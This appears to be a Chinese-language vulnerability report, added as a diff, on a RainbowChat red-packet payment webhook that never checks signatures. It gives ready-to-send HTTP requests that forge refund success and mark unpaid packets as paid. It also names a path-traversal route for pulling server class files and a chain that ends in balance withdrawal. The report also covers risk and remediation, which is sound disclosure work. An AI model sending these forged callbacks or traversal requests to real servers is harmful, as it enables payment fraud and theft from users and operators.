@@ -1,0 +1,84 @@
+# RainbowChat 红包 Webhook 零签名校验（匿名伪造资金状态）
+
+## 受影响端点
+- POST https://<TARGET>/rainbowchat-pro/webhook/redpacket?payment_method=drixpay   （红包支付成功回调）
+- POST https://<TARGET>/rainbowchat-pro/webhook/redpacket/refund                   （红包退款回调）
+
+## 前置条件
+- 目标部署 RainbowChat / rainbowchat-pro（Tomcat），WEB-INF/classes 下存在：
+  com/evaserver/chat/http/logic/RedPacketWebhookServlet.class
+  com/evaserver/chat/http/logic/RedPacketRefundWebhookServlet.class
+  com/evaserver/payment/DrixPayProvider.class
+- 网络可达；无需账号 / Cookie / Token / 签名 / 来源 IP 白名单。
+- 需要一个红包单号 packet_id（可来自同站未授权 1018/27/8 红包领取记录与退款流水接口；
+  未授权测试一律用不存在的单号，如 RP9999999999）。
+
+## 复现
+
+### 0. 阴性对照（证明不是 WAF 统一响应）
+```
+POST /rainbowchat-pro/webhook/redpacket/refund HTTP/2
+Host: <TARGET>
+Content-Type: application/json
+
+notjson
+```
+响应：HTTP/2 200, Content-Type: text/plain;charset=UTF-8, 4 bytes → `fail`
+（JSON 解析异常分支被触达，说明请求确实进入业务 Servlet）
+
+### 1. 伪造退款成功
+```
+POST /rainbowchat-pro/webhook/redpacket/refund HTTP/2
+Host: <TARGET>
+Content-Type: application/json
+
+{"refund_no":"RF9999999999","trade_no":"RP9999999999","status":"SUCCESS"}
+```
+响应：HTTP/2 200, 7 bytes → `success`
+代码路径：updateRefundRecordByTradeNo(trade_no, refund_no, 1)
+
+### 2. 伪造红包已支付
+```
+POST /rainbowchat-pro/webhook/redpacket?payment_method=drixpay HTTP/2
+Host: <TARGET>
+Content-Type: application/json
+
+{"order_id":"RP9999999999","trade_no":"TX9999999999","status":"SUCCESS"}
+```
+响应：HTTP/2 200, 7 bytes → `success`
+代码路径：
+```
+UPDATE im_red_packet SET status = ? WHERE packet_id = ? AND status = ?
+-- 即 SET status=1 WHERE packet_id=<order_id> AND status=0
+```
+随后服务端触发红包消息，向收发双方 / 群成员推送。
+
+三次请求均未携带 Cookie / Token / Authorization / X-Signature，服务端照常受理。
+
+## 代码侧定性（字节码）
+- RedPacketWebhookServlet.class（13159B，magic cafebabe）：X-Signature 取值后仅作为
+  handleCallback 第二参透传；orderId 直接来自请求体并进入上述 UPDATE。
+- DrixPayProvider.class（19047B）：handleCallback 方法体（96 字节）只有 aload_1(body)，
+  签名参数从未被读取；无来源 IP 白名单、时间戳、nonce 校验。
+- 取 class 的方式：同站 /rainbowchat-pro/ShortVideoDownloader 未授权路径穿越
+  （file_md5 内 ../ 与 / 需 URL 编码，基目录下钻到 tomcat/webapps/rainbowchat-pro/WEB-INF/classes/）。
+- 反汇编：本机无 javap 时可用简易 class 反汇编脚本，或用 javap -c -p。
+
+## 判据
+- body == `success`：报文进入业务处理，未被签名层拦截。
+- 落库实锤：先用未授权流水接口读 packet_id 的 status 作基线，打第 2 步后回读
+  status 0→1、owner 会话收到红包消息（有授权前提下才可用真实单号）。
+- body == `fail`：JSON 解析/持久化失败；先核对字段名与 status 字面量。
+- 404/空体或 403/HTML：前缀/映射不对或边缘 WAF，不能据此判定漏洞不存在。
+
+## 风险
+- 未支付红包可被伪造成已支付 → 收款方无真实入金即取得可领取/可提现的红包余额。
+- 退款记录可被伪造成成功 → 资金状态与真实通道对账脱节（重复退款/账目污染）。
+- 组合已有未授权读取（1018/27/8 流水、1018/27/22 钱包余额、1018/27/7 绑定劫持）
+  可形成「读单号 → 置已支付 → 取余额/提现」的完整资金链。
+
+## 修复方向
+- 回调必须验签（X-Signature 真正参与 HMAC/RSA 校验），并校验来源 IP 白名单、
+  时间戳新鲜度与 nonce 防重放。
+- order_id / trade_no 必须与通道侧订单对账（金额、渠道流水号一致）后再改状态。
+- 状态机只允许合法迁移（pending→paid 只能由已验签回调触发），并对异常报文告警。
